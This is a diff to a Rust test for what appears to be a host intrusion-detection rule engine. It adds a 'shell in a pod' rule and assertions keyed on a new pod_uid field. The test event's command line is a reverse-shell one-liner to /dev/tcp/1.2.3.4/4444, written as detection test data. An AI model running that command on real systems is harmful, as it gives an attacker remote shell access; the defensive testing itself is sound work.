@@ -183,6 +183,9 @@ fn host_rules() {
 - id: H2
   title: root ok
   host: { event: auth, match: { outcome: success, user: '^root$' } }
+- id: H3
+  title: shell in a pod
+  host: { event: process, match: { name: '^bash$', pod_uid: '.' } }
 "#,
     );
     let ev = |user: &str| HostEvent::ProcessStart {
@@ -193,9 +196,19 @@ fn host_rules() {
         exe: None,
         cmdline: "bash -c bash -i >& /dev/tcp/1.2.3.4/4444 0>&1".into(),
         user: Some(user.into()),
+        cgroup: None,
+        unit: None,
+        container: None,
+        pod_uid: None,
     };
     assert!(set.host[0].matches(&ev("alice")));
     assert!(!set.host[0].matches(&ev("backup")));
+    assert!(!set.host[2].matches(&ev("alice")));
+    let mut in_pod = ev("alice");
+    if let HostEvent::ProcessStart { pod_uid, .. } = &mut in_pod {
+        *pod_uid = Some("6c0c5234-e10b-4a10-ba91-99917f8b1dc9".into());
+    }
+    assert!(set.host[2].matches(&in_pod));
     let auth = HostEvent::Auth {
         ts: Timestamp::now(),
         service: "sshd".into(),
